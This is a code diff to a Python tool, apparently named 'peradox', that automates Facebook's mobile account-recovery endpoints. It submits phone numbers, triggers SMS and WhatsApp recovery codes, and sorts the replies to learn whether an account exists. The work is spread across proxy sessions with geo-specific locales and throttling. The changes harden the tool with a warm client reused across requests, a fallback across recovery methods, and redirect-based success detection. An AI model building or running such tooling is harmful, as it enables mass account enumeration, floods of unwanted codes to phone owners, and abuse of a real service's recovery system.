@@ -10,11 +10,6 @@ import httpx
 from peradox.engine.geo import GeoProfile
 from peradox.engine.pool import Session
 
-UA = (
-    "Mozilla/5.0 (Linux; Android 14; SM-A536B) AppleWebKit/537.36 "
-    "(KHTML, like Gecko) Chrome/126.0.0.0 Mobile Safari/537.36"
-)
-
 IDENTIFY = "https://m.facebook.com/login/identify/"
 INITIATE = "https://m.facebook.com/ajax/recover/initiate/"
 
@@ -24,11 +19,12 @@ _NO_ACCOUNT = re.compile(
     r"couldn't find your account|could not find your account|no account found|"
     r"not find your account|no search results",
 )
-_CONFIRMED = re.compile(r"sent a code|we sent|enter the code")
+_CONFIRMED = re.compile(r"sent a code|we sent|enter the code|code sent|confirmation code")
 _MASKED = re.compile(r"(\+\d[\d\s\u2022*]{5,}\d|[\w.+-]+@[\w.-]+\.[a-z]{2,})", re.I)
 
 RETRYABLE = frozenset({"RATE_LIMITED", "PROXY_FAIL", "UNKNOWN"})
 TERMINAL = frozenset({"OK_SMS", "NO_ACCOUNT", "CHECKPOINT", "2FA"})
+RM_ORDER = ("sms", "whatsapp")
 
 
 @dataclass(frozen=True)
@@ -59,12 +55,15 @@ def mask(body: str) -> str | None:
 
 
 def classify(status: int, body: str, location: str | None) -> Outcome:
-    """Success first, then the failure shapes. Checkpoint is last, not first."""
-    lowered = body.removeprefix("for (;;);").lower()
+    """Structure first. Text only as a fallback."""
     loc = (location or "").lower()
+    lowered = body.removeprefix("for (;;);").lower()
 
     if status == 429 or "temporarily blocked" in lowered or "please try again later" in lowered:
         return Outcome("RATE_LIMITED")
+    # The one locale-independent success signal: a redirect into the code step.
+    if status in (301, 302, 303) and "recover/code" in loc:
+        return Outcome("OK_SMS", mask(body))
     if _CONFIRMED.search(lowered):
         return Outcome("OK_SMS", mask(body))
     if _NO_ACCOUNT.search(lowered):
@@ -77,58 +76,62 @@ def classify(status: int, body: str, location: str | None) -> Outcome:
 
 
 class Trigger:
-    """Executes the two-request chain through one session."""
+    """Executes the two-request chain through one warm session."""
 
     def __init__(self, timeout: float) -> None:
         self.timeout = timeout
 
     async def run(self, session: Session, number: str, geo: GeoProfile) -> Outcome:
+        client = session.client
+        if client is None:
+            return Outcome("PROXY_FAIL")
+
         await session.bucket.take()
-        headers = {
-            "Accept-Language": geo.accept_lang,
-            "User-Agent": UA,
-            "X-Requested-With": "XMLHttpRequest",
-            "Accept": "*/*",
-        }
         try:
-            async with httpx.AsyncClient(
-                proxy=session.proxy_url,
+            first = await client.post(
+                f"{IDENTIFY}?ctx=recover&locale={geo.locale}",
+                data={"ctx": "recover", "email": number, "did_submit": "Search"},
                 follow_redirects=True,
-                timeout=self.timeout,
-                headers=headers,
-            ) as client:
-                client.cookies.set("locale", geo.locale)
-                first = await client.post(
-                    f"{IDENTIFY}?ctx=recover&locale={geo.locale}",
-                    data={"ctx": "recover", "email": number, "did_submit": "Search"},
-                )
-                landed = str(first.url).lower()
-                body = first.text
-                ars = parse_ars(body)
-
-                if ars is None:
-                    if first.status_code == 429:
-                        return Outcome("RATE_LIMITED")
-                    if _NO_ACCOUNT.search(body.lower()):
-                        return Outcome("NO_ACCOUNT")
-                    if _CONFIRMED.search(body.lower()):
-                        return Outcome("OK_SMS", mask(body))
-                    if "checkpoint" in landed:
-                        return Outcome("CHECKPOINT")
-                    return Outcome("UNKNOWN")
-
-                second = await client.post(
-                    f"{INITIATE}?ars={ars}&rm=sms&spc=0&fl=default_recover&wsr=0&__a=1",
-                    data={"recover_method": "sms", "rm": "sms", "ars": ars},
-                )
-                return classify(
-                    second.status_code,
-                    second.text,
-                    second.headers.get("location"),
-                )
+            )
         except (httpx.ProxyError, httpx.ConnectError, httpx.ConnectTimeout):
             return Outcome("PROXY_FAIL")
         except (httpx.ReadTimeout, httpx.RemoteProtocolError):
             return Outcome("PROXY_FAIL")
         except httpx.HTTPError:
             return Outcome("UNKNOWN")
+
+        if first.status_code == 429:
+            return Outcome("RATE_LIMITED")
+
+        body = first.text
+        ars = parse_ars(body)
+        if ars is None:
+            lowered = body.lower()
+            if _NO_ACCOUNT.search(lowered):
+                return Outcome("NO_ACCOUNT")
+            if _CONFIRMED.search(lowered):
+                return Outcome("OK_SMS", mask(body))
+            if "checkpoint" in str(first.url).lower():
+                return Outcome("CHECKPOINT")
+            return Outcome("UNKNOWN")
+
+        outcome = Outcome("UNKNOWN")
+        for rm in RM_ORDER:
+            await session.bucket.take()
+            try:
+                second = await client.post(
+                    f"{INITIATE}?ars={ars}&rm={rm}&spc=0&fl=default_recover&wsr=0&__a=1",
+                    data={"recover_method": rm, "rm": rm, "ars": ars},
+                    follow_redirects=False,
+                )
+            except (httpx.ProxyError, httpx.ConnectError, httpx.ConnectTimeout):
+                return Outcome("PROXY_FAIL")
+            except (httpx.ReadTimeout, httpx.RemoteProtocolError):
+                return Outcome("PROXY_FAIL")
+            except httpx.HTTPError:
+                return Outcome("UNKNOWN")
+
+            outcome = classify(second.status_code, second.text, second.headers.get("location"))
+            if outcome.state != "UNKNOWN":
+                return outcome
+        return outcome
